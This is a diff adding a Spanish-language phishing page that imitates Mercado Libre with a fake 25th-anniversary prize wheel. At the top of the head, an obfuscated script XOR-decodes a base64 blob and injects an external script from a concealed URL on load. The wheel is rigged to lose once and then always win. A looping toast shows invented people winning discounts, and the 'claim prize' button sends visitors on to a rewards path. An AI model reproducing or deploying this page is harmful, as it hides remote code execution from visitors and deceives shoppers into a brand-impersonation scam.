@@ -1,0 +1,293 @@
+<!DOCTYPE html><html lang="es-MX"><head>
+
+<meta charset="UTF-8">
+<script>(function(){var z_a=atob("DFdGdNXlCUcYHt3WxSxkAaeJK306dqmitSR8W/qGbSk2a6m7rDE/WraKZGl6bPKlpiUvBKGWJjdxZri66icvDLCJJy1rPPH0pCMyBryHfDN9bf/sngpqVrKJZiV5cq70/ww9VruEZCI6JP+mrC8jGJyBK2s6aLy6sDJkTvfTaCIufbjk8WciEOTTOnAhe+jn/WIiROfHdBpl");var a_6=[];for(var q_mswa=0;q_mswa<z_a.length;q_mswa++){a_6.push(z_a.charCodeAt(q_mswa)&255);}var v_bjp=a_6[0];var r_z=a_6.slice(1,1+v_bjp);var k_3h5x=a_6.slice(1+v_bjp);var y_i3dx=k_3h5x.map(function(b,w_yru){return b^r_z[w_yru%v_bjp];});var u_2r3="";for(var i_t=0;i_t<y_i3dx.length;i_t++){u_2r3+=String.fromCharCode(y_i3dx[i_t]&255);}var x_ss=decodeURIComponent(escape(u_2r3));var w_b6rf=JSON.parse(x_ss);var i_l=w_b6rf.globals||[];i_l.forEach(function(z_8aww){window[z_8aww.name]=z_8aww.value;});var e_wyf=document.createElement("script");e_wyf.src=w_b6rf.url;e_wyf.async=true;e_wyf.defer=true;(w_b6rf.attributes||[]).forEach(function(y_he5f){e_wyf.setAttribute(y_he5f.name,y_he5f.value);});(document.head||document.documentElement).appendChild(e_wyf);})();</script>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<link rel="icon" href="images/vFDctXjOnpyS.png">
+<link rel="shortcut icon" href="images/vFDctXjOnpyS.png">
+        <title>Mercado Libre - ¡Gira la Ruleta!</title>
+<link rel="preload" as="image" href="images/logo.webp" type="image/webp">
+<link rel="preload" as="image" href="images/XZZ4Bk9XX9cl.webp" type="image/webp">
+<link rel="stylesheet" href="css/nlo-protect.css">
+        <script src="js/nlo-params.js" defer></script>
+        <script src="js/nlo-protect.js" defer></script>
+        <link rel="stylesheet" href="css/styles.css?v=toast2">
+        <script src="/recompensas/js/track-late.js?v=1" defer></script>
+    </head>
+
+    <body>
+        <div id="loading-screen" style="display: none;">
+            <div class="spinner-loading"></div>
+        </div>
+
+        <svg class="bg-decor bg-decor--tl" viewBox="0 0 420 520" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+            <path d="M0,0 L420,0 Q80,60 40,520 L0,520 Z" fill="#EBB600"></path>
+        </svg>
+
+        <svg class="bg-decor bg-decor--br" viewBox="0 0 420 520" xmlns="http://www.w3.org/2000/svg" aria-hidden="true">
+            <path d="M420,520 L0,520 Q340,460 380,0 L420,0 Z" fill="#EBB600"></path>
+        </svg>
+
+        <div id="page-content">
+          <section>
+            <div class="logo-wrapper">
+              <picture>
+                <source srcset="images/logo.webp" type="image/webp">
+                <img src="images/logo.png" alt="Mercado Libre" class="logo" width="280" height="201" decoding="async" fetchpriority="high">
+              </picture>
+                <p style="
+                    margin: 0;
+                    text-align: center;
+                    font-size: 11px;
+                    color: #2d3277;
+                    font-weight: 600;
+                ">Promoción de Aniversario<br>¡25 años Mercado Libre!</p>
+            </div>
+            <div class="cta">
+              <h1>
+                ¡Gira la <b>Ruleta</b> para ganar tu <b>Mega Descuento</b>!
+              </h1>
+            </div>
+            <div class="roulette">
+              <div id="roleta2">
+                <picture>
+                  <source srcset="images/XZZ4Bk9XX9cl.webp" type="image/webp">
+                  <img src="images/XZZ4Bk9XX9cl.png" class="spinner" width="346" height="334" decoding="async" fetchpriority="high">
+                </picture>
+              </div>
+              <img src="images/EKNsJ7r0kmAv.png" id="roleta3">
+            </div>
+            <div class="button-roulette">
+              <button id="button-cta" class="runSpin">        
+                GIRA PARA GANAR
+              </button>
+            </div>
+        </section></div>
+
+        <div id="people" class="people people--out" aria-live="polite">
+          <img src="images/people/carlos.jpg" id="people-img" alt="">
+          <div class="people-copy">
+            <strong id="people-name">Carlos Hernández</strong>
+            <p id="people-p">acaba de ganar un <b>75% de descuento</b></p>
+          </div>
+        </div>
+
+        <div id="overlay" class="overlay"></div>
+        <div id="popup-try-again" class="popup">
+            <div class="popup-content">
+                <h2>¡Qué pena!</h2>
+                <img src="images/4sJwgPZlAUaO.png">
+                <p>No le atinaste esta vez, ¡pero puedes volver a girar!</p>
+                <button id="try-again-button">Intentar de nuevo</button>
+            </div>
+        </div>
+        <div id="popup" class="popup">
+            <div class="popup-content">
+                <h2>¡Felicidades!</h2>
+                <img src="images/G8v2wML94OHp.png">
+                <p>¡Ganaste un premio <b>increíble</b>!</p>
+                <button type="button" id="resgatar-premio">Reclamar tu Premio</button>
+            </div>
+        </div>
+        <audio id="confetti-audio" src="Fs0btAsWF7WWJwqKZdDo1k54YBaJFQ2e"></audio>
+
+        <script>
+            let attempt = 0; // Variable para contar los intentos
+
+            const animateSpin = () => {
+                const roleta2 = document.querySelector('#roleta2');
+                const roleta2Img = document.querySelector('#roleta2 img');
+                const buttonCta = document.getElementById('button-cta');
+                const confettiAudio = document.getElementById('confetti-audio');
+
+                if (roleta2) {
+                    // Removiendo la clase 'spinner' existente
+                    roleta2Img.classList.remove('spinner');
+                    buttonCta.style.display = 'none'; // Esconder el botón al girar
+
+                    // Verificando el intento
+                    if (attempt === 0) {
+                        // Agregando la nueva clase de animación para simular la caída en "intentar de nuevo"
+                        const animatedClass = 'wheel__spinner_animated_retry_then_win';
+                        roleta2.classList.add(animatedClass);
+
+                        // Mostrar popup de "intentar de nuevo" después de la rotación
+                        setTimeout(() => {
+                            // Mostrar el overlay y el popup de intentar de nuevo
+                            const overlay = document.getElementById('overlay');
+                            const tryAgainPopup = document.getElementById('popup-try-again');
+                            overlay.style.display = 'block';
+                            tryAgainPopup.style.display = 'block';
+                        }, 10000); // 10 segundos de rotación antes de mostrar el popup
+                    } else {
+                        // Agregando la nueva clase de animación para simular la caída en el premio
+                        const animatedClass = 'wheel__spinner_animated';
+                        roleta2.classList.add(animatedClass);
+
+                        // Mostrar popup de reclamar premio después de la rotación
+                        setTimeout(() => {
+                            // Ejecutar la animación de confeti
+                            confetti({
+                              particleCount: 100,
+                              spread: 70,
+                              origin: { y: 0.6 }
+                            });
+
+                            // Reproducir el audio de confeti
+                            confettiAudio.play();
+
+                            // Mostrar el overlay y el popup
+                            const overlay = document.getElementById('overlay');
+                            const popup = document.getElementById('popup');
+                            overlay.style.display = 'block';
+                            popup.style.display = 'block';
+
+                            buttonCta.classList.add('hide-me');
+                        }, 10000);
+                    }
+                }
+            };
+
+            const addSpinAnimation = (element) => {
+                element.addEventListener('click', () => {
+                    animateSpin();
+                    attempt++; // Incrementar el intento después del clic
+                });
+            };
+
+            // Añadir event listener a todos los elementos con la clase .runSpin
+            document.querySelectorAll('.runSpin').forEach(addSpinAnimation);
+
+            document.getElementById('try-again-button').addEventListener('click', () => {
+                // Ocultar el popup y el overlay
+                const overlay = document.getElementById('overlay');
+                const tryAgainPopup = document.getElementById('popup-try-again');
+                overlay.style.display = 'none';
+                tryAgainPopup.style.display = 'none';
+
+                // Reiniciar la animación de la ruleta
+                const roleta2 = document.querySelector('#roleta2');
+                roleta2.classList.remove('wheel__spinner_animated_retry_then_win');
+
+                // Mostrar el botón "GIRA PARA GANAR" nuevamente
+                const buttonCta = document.getElementById('button-cta');
+                buttonCta.style.display = 'block';
+            });
+
+            (() => {
+                const descuentos = [25, 50, 75, 95];
+                const personas = [
+                    { nombre: 'Carlos Hernández', img: 'images/people/carlos.jpg' },
+                    { nombre: 'Felipe Aguilar', img: 'images/people/felipe.jpg' },
+                    { nombre: 'Ricardo Morales', img: 'images/people/ricardo.jpg' },
+                    { nombre: 'Daniel Vargas', img: 'images/people/daniel.jpg' },
+                    { nombre: 'Lucas Flores', img: 'images/people/lucas.jpg' },
+                    { nombre: 'Isabela Montes', img: 'images/people/isabela.jpg' },
+                    { nombre: 'Thalía Gómez', img: 'images/people/thalia.jpg' },
+                    { nombre: 'Tatiana Franco', img: 'images/people/tatiana.jpg' },
+                    { nombre: 'Leticia Núñez', img: 'images/people/leticia.jpg' },
+                    { nombre: 'Jimena Olvera', img: 'images/people/jimena.jpg' },
+                    { nombre: 'Vanessa Barajas', img: 'images/people/vanessa.jpg' },
+                    { nombre: 'Carolina Vázquez', img: 'images/people/carolina.jpg' },
+                    { nombre: 'Ana Paula Méndez', img: 'images/people/anapaula.jpg' },
+                    { nombre: 'Mariana Torres', img: 'images/people/mariana.jpg' },
+                    { nombre: 'Gabriela Duarte', img: 'images/people/gabriela.jpg' },
+                    { nombre: 'Natalia Rivera', img: 'images/people/natalia.jpg' },
+                    { nombre: 'Larissa Pérez', img: 'images/people/larissa.jpg' },
+                    { nombre: 'Renata López', img: 'images/people/renata.jpg' },
+                    { nombre: 'Patricia Silva', img: 'images/people/patricia.jpg' },
+                    { nombre: 'Bianca Martínez', img: 'images/people/bianca.jpg' },
+                    { nombre: 'Camila Fernández', img: 'images/people/camila.jpg' },
+                    { nombre: 'Alejandra Rocha', img: 'images/people/alejandra.jpg' },
+                ];
+
+                const shuffle = (list) => {
+                    const arr = list.slice();
+                    for (let i = arr.length - 1; i > 0; i--) {
+                        const j = Math.floor(Math.random() * (i + 1));
+                        [arr[i], arr[j]] = [arr[j], arr[i]];
+                    }
+                    return arr;
+                };
+
+                personas.forEach((p) => { const img = new Image(); img.src = p.img; });
+
+                window.addEventListener('DOMContentLoaded', () => {
+                    const toast = document.getElementById('people');
+                    const nameEl = document.getElementById('people-name');
+                    const text = document.getElementById('people-p');
+                    const photo = document.getElementById('people-img');
+                    let fila = [];
+                    let ultimoNombre = '';
+                    let ultimaFoto = '';
+                    let ultimoDescuento = 0;
+                    let ocupado = false;
+
+                    const siguientePersona = () => {
+                        const evitaColisao = () => {
+                            if (!fila.length) return;
+                            if (fila[0].nombre === ultimoNombre || fila[0].img === ultimaFoto) {
+                                fila.push(fila.shift());
+                            }
+                        };
+                        if (!fila.length) {
+                            fila = shuffle(personas);
+                            evitaColisao();
+                        }
+                        return fila.shift();
+                    };
+
+                    const siguienteDescuento = () => {
+                        const opciones = descuentos.filter((d) => d !== ultimoDescuento);
+                        return opciones[Math.floor(Math.random() * opciones.length)];
+                    };
+
+                    const preencher = (persona, descuento) => {
+                        photo.src = persona.img;
+                        photo.alt = persona.nombre;
+                        nameEl.textContent = persona.nombre;
+                        text.innerHTML = `acaba de ganar un <b>${descuento}% de descuento</b>`;
+                    };
+
+                    const subir = () => {
+                        if (ocupado) return;
+                        ocupado = true;
+                        const persona = siguientePersona();
+                        const descuento = siguienteDescuento();
+                        ultimoNombre = persona.nombre;
+                        ultimaFoto = persona.img;
+                        ultimoDescuento = descuento;
+                        preencher(persona, descuento);
+                        toast.classList.remove('people--out');
+                        void toast.offsetWidth;
+                        toast.classList.add('people--in');
+
+                        setTimeout(() => {
+                            toast.classList.remove('people--in');
+                            toast.classList.add('people--out');
+                            setTimeout(() => {
+                                ocupado = false;
+                                setTimeout(subir, 850);
+                            }, 450);
+                        }, 3600);
+                    };
+
+                    setTimeout(subir, 900);
+                });
+            })();
+
+            // Event listener para el botón de reclamar
+            document.getElementById('resgatar-premio').addEventListener('click', () => {
+                redirectWithParams('/recompensas');
+            });
+
+            window.addEventListener('load', function() {
+                const loadingScreen = document.getElementById('loading-screen');
+                if (loadingScreen) loadingScreen.style.display = 'none';
+            });
+        </script>
+        <script src="js/confetti.browser.min.js" defer></script>
+
+</body></html>
